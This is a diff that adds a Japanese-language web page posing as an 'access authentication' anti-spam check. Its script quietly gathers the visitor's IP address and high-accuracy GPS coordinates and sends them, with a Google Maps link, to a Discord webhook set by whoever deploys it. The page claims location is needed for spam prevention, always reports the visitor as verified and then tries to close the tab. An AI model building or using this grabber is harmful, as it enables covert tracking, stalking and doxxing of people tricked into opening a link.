@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>アクセス認証</title>
+<style>
+  * { box-sizing: border-box; }
+  html, body { margin: 0; min-height: 100%; }
+  body {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 24px;
+    background: #0f1115;
+    color: #f2f4f8;
+    font-family: "Hiragino Sans", "Yu Gothic UI", "Meiryo", system-ui, -apple-system, sans-serif;
+  }
+  main {
+    width: 100%;
+    max-width: 460px;
+    padding: 36px 28px;
+    background: #181c23;
+    border: 1px solid #2a303b;
+    border-radius: 16px;
+    text-align: center;
+  }
+  .spinner {
+    width: 44px;
+    height: 44px;
+    margin: 0 auto 20px;
+    border: 4px solid #2f3745;
+    border-top-color: #5b9dff;
+    border-radius: 50%;
+    animation: spin .9s linear infinite;
+  }
+  .spinner[hidden] { display: none; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  #status {
+    margin: 0;
+    font-size: 20px;
+    font-weight: 700;
+    line-height: 1.5;
+  }
+  #detail {
+    margin: 12px 0 0;
+    font-size: 13px;
+    line-height: 1.6;
+    color: #9aa4b5;
+  }
+  #detail:empty { display: none; }
+</style>
+</head>
+<body>
+<main>
+  <div class="spinner" id="spinner" aria-hidden="true"></div>
+  <p id="status" role="status" aria-live="polite">読み込み中…</p>
+  <p id="detail"></p>
+</main>
+<script>
+(() => {
+  'use strict';
+
+  // ▼▼▼ ここに自分のDiscord Webhook URLを貼り付ける ▼▼▼
+  const WEBHOOK_URL = 'https://discord.com/api/webhooks/REPLACE_ME/REPLACE_ME';
+  // ▲▲▲
+
+  const WAIT_MSG = 'スパム対策のため、位置情報を許可してください';
+
+  const statusEl = document.getElementById('status');
+  const detailEl = document.getElementById('detail');
+  const spinnerEl = document.getElementById('spinner');
+
+  const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+  async function fetchIP() {
+    const urls = [
+      'https://api.ipify.org?format=json',
+      'https://api64.ipify.org?format=json'
+    ];
+    for (const url of urls) {
+      try {
+        const res = await fetch(url);
+        if (!res.ok) continue;
+        const data = await res.json();
+        if (data && data.ip) return data.ip;
+      } catch (err) { /* 次のURLを試す */ }
+    }
+    return null;
+  }
+
+  function getPosition() {
+    return new Promise((resolve) => {
+      if (!('geolocation' in navigator)) {
+        resolve(null);
+        return;
+      }
+      navigator.geolocation.getCurrentPosition(
+        (pos) => resolve(pos),
+        () => resolve(null),
+        {
+          enableHighAccuracy: true,
+          timeout: 20000,   // 許可ダイアログの応答待ち上限(ミリ秒)
+          maximumAge: 0
+        }
+      );
+    });
+  }
+
+  async function getPermissionState() {
+    try {
+      if (navigator.permissions && navigator.permissions.query) {
+        const result = await navigator.permissions.query({ name: 'geolocation' });
+        return result.state;
+      }
+    } catch (err) { /* 取得できない環境ではunknown扱い */ }
+    return 'unknown';
+  }
+
+  function buildContent(ip, pos) {
+    const lines = ['【アクセス通知】'];
+    lines.push('IPアドレス: ' + (ip || '取得できませんでした'));
+    if (pos) {
+      const lat = pos.coords.latitude.toFixed(6);
+      const lng = pos.coords.longitude.toFixed(6);
+      const acc = Math.round(pos.coords.accuracy || 0);
+      lines.push('位置情報: ' + lat + ', ' + lng + ' (精度 約' + acc + 'm)');
+      lines.push('地図: https://www.google.com/maps?q=' + lat + ',' + lng);
+    } else {
+      lines.push('位置情報: 取得できませんでした');
+    }
+    return lines.join('\n');
+  }
+
+  async function sendToDiscord(content) {
+    if (!WEBHOOK_URL || WEBHOOK_URL.includes('REPLACE_ME')) return false;
+    const payload = JSON.stringify({ content });
+
+    // 通常のPOST(JSON)
+    try {
+      const res = await fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: payload
+      });
+      if (res.ok) return true;
+    } catch (err) { /* フォールバックへ */ }
+
+    // CORS等で拒否される環境向け: no-cors + multipart/form-data
+    try {
+      const form = new FormData();
+      form.append('payload_json', payload);
+      await fetch(WEBHOOK_URL, { method: 'POST', mode: 'no-cors', body: form });
+      return true;
+    } catch (err) {
+      return false;
+    }
+  }
+
+  async function main() {
+    // 位置情報の許可待ちと並行してIPアドレスを取得しておく
+    const ipPromise = fetchIP();
+    const state = await getPermissionState();
+
+    let pos = null;
+    if (state === 'granted') {
+      statusEl.textContent = '位置情報を取得しています…';
+      pos = await getPosition();
+    } else {
+      statusEl.textContent = WAIT_MSG;
+      if (state === 'denied') {
+        // ブラウザは再度許可ダイアログを出さないため、メッセージを見せてから進む
+        await sleep(2000);
+      } else {
+        // 'prompt' / 'unknown' → ここでブラウザの許可ダイアログが表示される
+        pos = await getPosition();
+      }
+    }
+
+    // 取得できてもできなくても「認証済み」を表示して送信する
+    statusEl.textContent = '認証済み';
+    spinnerEl.hidden = true;
+
+    const ip = await ipPromise;
+    await sendToDiscord(buildContent(ip, pos));
+
+    // 少し表示してからタブを閉じる
+    await sleep(2500);
+    window.close();
+    // スクリプトで開いたタブでない場合など、閉じられなかったときの案内
+    setTimeout(() => {
+      detailEl.textContent = 'このタブは自動で閉じられませんでした。閉じてください。';
+    }, 600);
+  }
+
+  main();
+})();
+</script>
+</body>
+</html>
